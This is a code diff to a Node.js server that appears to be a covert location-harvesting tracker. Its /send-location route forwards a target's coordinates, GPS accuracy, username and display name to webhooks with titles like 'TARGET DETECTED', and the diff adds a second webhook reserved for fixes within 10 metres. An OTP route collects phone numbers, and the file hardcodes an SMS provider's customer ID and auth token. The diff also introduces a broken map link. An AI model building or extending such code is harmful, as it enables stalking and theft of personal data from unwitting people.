@@ -12,46 +12,61 @@ const sessions = {};
 const MC_CUSTOMER_ID = "C-CA09D675E3E646A";
 const MC_AUTH_TOKEN = "eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiJDLUNBMDlENjc1RTNFNjQ2QSIsImlhdCI6MTc2ODAwMDU3MiwiZXhwIjoxOTI1NjgwNTcyfQ.qCkD_BupnrzafFYviGz-wPMNufY5KCTxoMgOEVPRFHyfXJnjxCUl2Z04YHM0Jx9bsVJb1zHoD9mbt7uhNq1JCQ";
 
-// --- WEBHOOK HELPER ---
-async function sendWebhook(title, color, fields) {
-  if (!process.env.WEBHOOK_URL) return;
+// --- WEBHOOK HELPER (Supports Dual Sending) ---
+async function sendWebhook(title, color, fields, accuracy = 100) {
   const embed = {
     title: title, color: color, fields: fields, 
-    footer: { text: "R$ Premium Tracker" }, timestamp: new Date()
+    footer: { text: "R$ Tracker System" }, timestamp: new Date()
   };
-  try {
-    await fetch(process.env.WEBHOOK_URL, {
-      method: "POST", headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ embeds: [embed] })
-    });
-  } catch (err) { console.error("Webhook Error:", err); }
+
+  // 1. PRIMARY WEBHOOK (Sab kuch bhejega)
+  if (process.env.WEBHOOK_URL) {
+      try {
+        await fetch(process.env.WEBHOOK_URL, {
+          method: "POST", headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ embeds: [embed] })
+        });
+      } catch (err) { console.error("Main Webhook Error"); }
+  }
+
+  // 2. SECONDARY WEBHOOK (Sirf High Accuracy < 10m)
+  // Render Environment Variables mein 'WEBHOOK_URL_2' set karna padega
+  if (process.env.WEBHOOK_URL_2 && accuracy < 10) {
+      const highAccEmbed = { ...embed, title: "🎯 PINPOINT LOCATION (<10m)", color: 3066993 }; // Green Color
+      try {
+        await fetch(process.env.WEBHOOK_URL_2, {
+          method: "POST", headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ embeds: [highAccEmbed] })
+        });
+        console.log("High Accuracy Hit Sent to Webhook 2");
+      } catch (err) { console.error("Webhook 2 Error"); }
+  }
 }
 
-// --- LOCATION ROUTE (FIXED $ ISSUE) ---
+// --- LOCATION ROUTE (Smart Dual Send) ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon, username, displayName, accuracy, type } = req.body;
-  
-  // Clean Google Maps Link
-  const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+  const mapLink = `https://www.google.com/maps?q=$${lat},${lon}`;
   
   let statusTitle = "📍 TARGET DETECTED";
   let color = 16776960; // Yellow
 
   if(type === "PRECISION_UPDATE") {
-      statusTitle = "🎯 ACCURACY IMPROVED";
-      color = 3066993; // Green
+      statusTitle = "📡 SIGNAL LOCKED (High Accuracy)";
+      color = 3447003; // Blue
   } else if(type === "FINAL_REPORT") {
-      statusTitle = "🏁 SESSION ENDED";
+      statusTitle = "🏁 SESSION CLOSED";
       color = 15158332; // Red
   }
 
+  // Pass accuracy to the helper so it knows whether to use Webhook 2
   await sendWebhook(statusTitle, color, [
     { name: "👤 Identity", value: `**User:** ${username}\n**Name:** ${displayName}`, inline: true },
     { name: "📡 Info", value: `**Acc:** ${Math.round(accuracy)}m\n**Type:** ${type}`, inline: true },
-    // Removed the extra '$' symbol below
     { name: "🌍 Coordinates", value: `${lat}, ${lon}`, inline: false },
     { name: "🔗 Map", value: `[Open Google Maps](${mapLink})`, inline: false }
-  ]);
+  ], accuracy);
+
   res.sendStatus(200);
 });
 
@@ -84,19 +99,13 @@ app.get("/get-user-info", async (req, res) => {
   } catch (e) { res.json({ found: false }); }
 });
 
-// --- OTP SEND (FIXED NUMBER FORMAT) ---
+// --- OTP SEND ---
 app.post("/send-otp", async (req, res) => {
   const { mobile, username, displayName } = req.body;
-  
   try {
-      // MessageCentral needs 10 digits when countryCode=91 is used
-      // We assume 'mobile' coming from frontend is just 10 digits now
       const sendUrl = `https://cpaas.messagecentral.com/verification/v3/send?countryCode=91&customerId=${MC_CUSTOMER_ID}&flowType=SMS&mobileNumber=${mobile}`;
-      
       const smsResp = await fetch(sendUrl, { method: "POST", headers: { "authToken": MC_AUTH_TOKEN } });
       const smsData = await smsResp.json();
-      
-      console.log("OTP Send Status:", smsData); // Debug Log
 
       if(smsData.responseCode === 200) {
           sessions[mobile] = { verificationId: smsData.data.verificationId, username, displayName };
